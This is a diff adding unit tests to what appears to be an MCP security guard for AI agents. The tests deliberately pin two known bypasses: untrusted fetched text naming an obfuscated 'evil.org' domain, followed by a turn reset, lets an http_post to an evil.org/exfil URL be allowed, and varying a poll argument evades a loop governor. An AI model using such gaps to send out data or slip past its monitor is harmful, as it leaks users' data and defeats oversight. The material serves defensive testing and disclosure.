@@ -216,6 +216,102 @@ class TestMCPCageV40WireDIFC(unittest.TestCase):
                 )
                 self.assertEqual(r_ok.returncode, 0)
 
+    def test_7_two_turn_reset_and_nonvolatile_governor_boundaries(self) -> None:
+        """
+        Characterization tests pinning currently documented insecure v0.5.0 boundaries
+        (two-turn PUBLIC reset with unextracted domain & non-volatile governor arg mutation).
+
+        NOTE (AGENTS.md Section 4): These assertions intentionally pin current v0.5.0
+        behavior for paper transparency. Any future security fix closing either boundary
+        MUST flip these assertions to assert blocking/tripping AND add a generalized
+        bug-class mutation case in `tests/fuzz/` per AGENTS.md Section 4.
+        """
+        from mcp_cage.lattice import SessionTaintStateMachine
+        from mcp_cage._primitives import Integrity, Confidentiality, ToolSecurityProfile, ToolRole
+
+        with tempfile.TemporaryDirectory() as tmpdir:
+            ws = Path(tmpdir)
+            # Under SECRET confidentiality, reset_turn_integrity() still gates egress via SECRET ceiling
+            sm_sec = SessionTaintStateMachine(
+                db_path=ws / "t_sec.db",
+                audit_log_path=ws / "a_sec.jsonl",
+                session_id="s_sec",
+                correlate_with_default=False,
+            )
+            prof_u = ToolSecurityProfile(
+                server="web",
+                tool_name="fetch",
+                roles=frozenset({ToolRole.UNTRUSTED_SOURCE}),
+                source_integrity=Integrity.UNTRUSTED,
+                source_confidentiality=Confidentiality.SECRET,
+            )
+            sm_sec.on_tool_response(prof_u, "obfuscated domain: e v i l . o r g")
+            sm_sec.reset_turn_integrity()
+            prof_eg = ToolSecurityProfile(
+                server="net",
+                tool_name="http_post",
+                roles=frozenset({ToolRole.EXTERNAL_EGRESS_SINK}),
+            )
+            ev_sec = sm_sec.on_tool_call(prof_eg, {"url": "https://evil.org/exfil", "body": "x"})
+            self.assertNotEqual(ev_sec.decision.name, "ALLOW")
+
+            # Under PUBLIC confidentiality with an unextracted domain, reset_turn_integrity() restores TRUSTED
+            # (Future fix: flip to assertNotEqual(..., "ALLOW") + add tests/fuzz/ case per AGENTS.md §4)
+            sm_pub = SessionTaintStateMachine(
+                db_path=ws / "t_pub.db",
+                audit_log_path=ws / "a_pub.jsonl",
+                session_id="s_pub",
+                correlate_with_default=False,
+            )
+            prof_upub = ToolSecurityProfile(
+                server="web",
+                tool_name="fetch",
+                roles=frozenset({ToolRole.UNTRUSTED_SOURCE}),
+                source_integrity=Integrity.UNTRUSTED,
+                source_confidentiality=Confidentiality.PUBLIC,
+            )
+            sm_pub.on_tool_response(prof_upub, "obfuscated domain: e v i l . o r g")
+            sm_pub.reset_turn_integrity()
+            ev_pub = sm_pub.on_tool_call(prof_eg, {"url": "https://evil.org/exfil", "body": "x"})
+            self.assertEqual(ev_pub.decision.name, "ALLOW")
+
+        # Non-volatile argument mutation across 12 polls yields Z = 0.0 (documented boundary)
+        # (Future fix: flip to assertFalse(ok) / Z >= theta + add tests/fuzz/ case per AGENTS.md §4)
+        gov = CausalStateProgressGovernor(theta_circuit=4.0)
+        for i in range(12):
+            ok, _ = gov.record_step_and_check("poll_status", {"job_id": "job-1", "cursor_tag": f"step_{i}"}, "UNTRUSTED")
+            self.assertTrue(ok)
+        self.assertEqual(gov.zero_progress_score, 0.0)
+
+    def test_8_e7_public_json_has_no_non_ghsa_file_lines(self) -> None:
+        """Guardrail (R1): Public E7 result JSONs must contain ONLY published GHSA TP file:line hits and zero /tmp paths."""
+        import re
+
+        repo_root = Path(__file__).resolve().parents[2]
+        allowed_tp_file_lines = {
+            "a2a_agent_service.py:231",
+            "catc_mcp_server.py:147",
+            "mock_openapi.go:91",
+            "netbox_mcp_server.py:162",
+            "netbox_mcp_server.py:379",
+            "netbox_mcp_server.py:435",
+            "thousandeyes_mcp_server.py:97",
+        }
+        pat = re.compile(r"[\w./-]+\.(?:py|ts|js|go|rs|html):\d+")
+        for fn in ("results_e7_scanner_benchmark.json", "results_e7_codeql.json"):
+            p = repo_root / "benchmarks" / "rev2" / fn
+            if not p.exists():
+                continue
+            txt = p.read_text(encoding="utf-8")
+            self.assertNotIn("/tmp/", txt, f"Temporary path leaked into {fn}")
+            found = set(pat.findall(txt))
+            unexpected = found - allowed_tp_file_lines
+            self.assertEqual(
+                unexpected,
+                set(),
+                f"Non-GHSA file:line entries leaked into public {fn}: {sorted(unexpected)}",
+            )
+
 
 if __name__ == "__main__":
     unittest.main()
